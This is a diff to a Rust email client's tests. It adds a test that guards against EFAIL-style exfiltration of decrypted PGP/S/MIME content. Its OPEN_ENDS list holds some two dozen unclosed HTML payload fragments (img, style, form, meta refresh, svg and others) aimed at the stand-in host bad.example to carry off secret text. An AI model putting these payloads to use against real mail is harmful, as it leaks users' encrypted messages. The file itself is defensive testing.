@@ -120,7 +120,7 @@ fn open(raw: &str) -> MessageBody {
 }
 
 fn everything(b: &MessageBody) -> String {
-    format!("{} {} {}", b.text.as_deref().unwrap_or(""), b.html.as_deref().unwrap_or(""), b.files(b.html.as_deref().map(crate::mail::html_doc::convert).as_ref()).iter().map(|a| a.name.as_str()).collect::<Vec<_>>().join(" "))
+    format!("{} {} {}", b.text.as_deref().unwrap_or(""), b.html.concat(), b.files().iter().map(|a| a.name.as_str()).collect::<Vec<_>>().join(" "))
 }
 
 fn is_signed(v: &PgpView) -> bool {
@@ -259,6 +259,110 @@ fn what_stands_around_an_encrypted_part_is_said() {
     let shown = everything(&v.body);
     if is_signed(&v) || !v.part_signed || v.whole.is_some() || !shown.contains(EVIL) || !shown.contains("fake words") && !shown.contains("The fake") {
         bad.push(format!("a bad signature: {shown}"));
+    }
+    assert!(bad.is_empty(), "{} problems:\n{}", bad.len(), bad.join("\n"));
+}
+
+/// What anyone on the way can put around an encrypted part, to carry off its text ("EFAIL", direct exfiltration):
+/// something left open that swallows what comes next, or a style that hides it.
+pub const OPEN_ENDS: &[&str] = &[
+    "<img src=\"https://bad.example/?",
+    "<img src='https://bad.example/?",
+    "<img src=https://bad.example/?",
+    "<a href=\"https://bad.example/?",
+    "<a href=\"https://bad.example/?q=1\">",
+    "<base href=\"https://bad.example/\">",
+    "<style>* { display: none; color: #fff } body { background: url(https://bad.example/?",
+    "<style>@import 'https://bad.example/?",
+    "<link rel=stylesheet href=\"https://bad.example/?",
+    "<form action=https://bad.example/><textarea name=q>",
+    "<form action=https://bad.example/><input type=submit><select name=q><option>",
+    "<svg><image href=\"https://bad.example/?",
+    "<svg><foreignObject><img src=\"https://bad.example/?",
+    "<meta http-equiv=refresh content=\"0;url=https://bad.example/?",
+    "<div style=\"background: url(https://bad.example/?",
+    "<table background=\"https://bad.example/?",
+    "<img srcset=\"https://bad.example/?",
+    "<video poster=\"https://bad.example/?",
+    "<iframe srcdoc=\"<img src='https://bad.example/?",
+    "<!-- ",
+    "<title>",
+    "<noscript><plaintext>",
+    "<div style='display:none;font-size:0'>",
+    "<body bgcolor=white text=white><font color=white>",
+];
+
+/// The pages of a view, each as it is drawn, with the text in it.
+fn drawn(html: &[String]) -> Vec<(crate::mail::html_doc::Doc, String)> {
+    html.iter().map(|h| (crate::mail::html_doc::convert(h), crate::mail::html_doc::to_plain_text(h))).collect()
+}
+
+#[test]
+fn what_was_encrypted_cannot_be_carried_off() {
+    use crate::mail::html_doc::{ImageSrc, Item};
+    let _one = crate::data::pgpkeys::ONE_AT_A_TIME.lock().unwrap_or_else(|e| e.into_inner());
+    let gen_key = |n: &str, e: &str| pe::generate(n, e, "", KeyType::Curve25519, 0).unwrap();
+    let k = Keys { bob: gen_key("Bob", "bob@example.org"), alice: gen_key("Alice", "alice@example.org"), bob_smime: se::tests::alice_identity() };
+    crate::data::pgpkeys::only_for_test(vec![k.alice.clone(), pe::public_of(&k.bob)]);
+    let secret = "SECRETWORD";
+    // The secret text has quotes of its own, that close what was left open.
+    let inner_html = part("text/html; charset=utf-8", &format!("<p>{secret} \"quoted\" and 'quoted' </p><img src=\"https://news.example/pic.png\">"));
+    let inner_text = part("text/plain; charset=utf-8", &format!("{secret} \"quoted\" and 'quoted' > end"));
+    let mixed = |p: &[String]| multi("mixed", "mix-1", p);
+    let block = String::from_utf8(pe::encrypt(format!("{secret} \"q\" 'q' >").as_bytes(), std::slice::from_ref(&k.alice), None).unwrap()).unwrap().trim_end().replace("\r\n", "\n").replace('\n', "\r\n");
+    let mut bad = vec![];
+    for open_end in OPEN_ENDS {
+        let evil = part("text/html; charset=utf-8", open_end);
+        let close = part("text/html; charset=utf-8", "\"'></a></form></svg></textarea></style>--><p>bye</p>");
+        for (name, mail) in [
+            ("HTML", mixed(&[evil.clone(), k.encrypted(&inner_html, false), close.clone()])),
+            ("HTML, signed", mixed(&[evil.clone(), k.encrypted(&inner_html, true), close.clone()])),
+            ("text", mixed(&[evil.clone(), k.encrypted(&inner_text, false), close.clone()])),
+            ("inline", mixed(&[part("text/plain", &block), evil.clone(), close.clone()])),
+        ] {
+            let b = open(&format!("From: Bob <bob@example.org>\r\nTo: Alice <alice@example.org>\r\nMIME-Version: 1.0\r\n{mail}"));
+            let v = read(&b, None);
+            let mut no = |what: &str| bad.push(format!("{open_end} / {name}: {what}"));
+            let Some(w) = &v.whole else { no("nothing says that there is more"); continue };
+            // Never anything from the internet: not by itself, not for a sender you allowed, not by a tap.
+            for (auto, tapped) in [(false, false), (true, false), (false, true), (true, true)] {
+                if crate::ui::message::remote_allowed(w, auto, tapped) {
+                    no("pictures may load");
+                }
+            }
+            // The encrypted part by itself: only by a tap.
+            if crate::ui::message::remote_allowed(&v.body, true, false) || !crate::ui::message::remote_allowed(&v.body, false, true) {
+                no("the encrypted part's pictures");
+            }
+            if everything(&v.body).contains("bad.example") {
+                no("shown as part of it");
+            }
+            // And no address, of a picture or of a link, has any of the secret in it.
+            let a = w.apart.as_ref().unwrap();
+            for (d, _) in drawn(&w.html).iter().chain(&drawn(&a.0.html)).chain(&drawn(&a.1.html)) {
+                for i in &d.items {
+                    let (Item::Image { style, .. } | Item::Text { style, .. }) = i else { continue };
+                    let address = match i {
+                        Item::Image { src: ImageSrc::Remote(u), .. } => u.as_str(),
+                        _ => "",
+                    };
+                    if address.contains(secret) || style.link.as_ref().is_some_and(|l| l.contains(secret)) {
+                        no("the secret is in an address");
+                    }
+                }
+            }
+            if everything(&MessageBody { text: a.0.text.clone(), html: a.0.html.clone(), ..Default::default() }).contains(secret) {
+                no("the secret is under \"not encrypted\"");
+            }
+            // The encrypted part is there, drawn as if it stood alone.
+            let alone = if v.body.html.is_empty() { vec![mime::text_page(v.body.text.as_deref().unwrap())] } else { v.body.html.clone() };
+            let there = drawn(&w.html);
+            for p in drawn(&alone) {
+                if !p.1.contains(secret) || !there.contains(&p) {
+                    no("the encrypted part is hidden or drawn differently");
+                }
+            }
+        }
     }
     assert!(bad.is_empty(), "{} problems:\n{}", bad.len(), bad.join("\n"));
 }
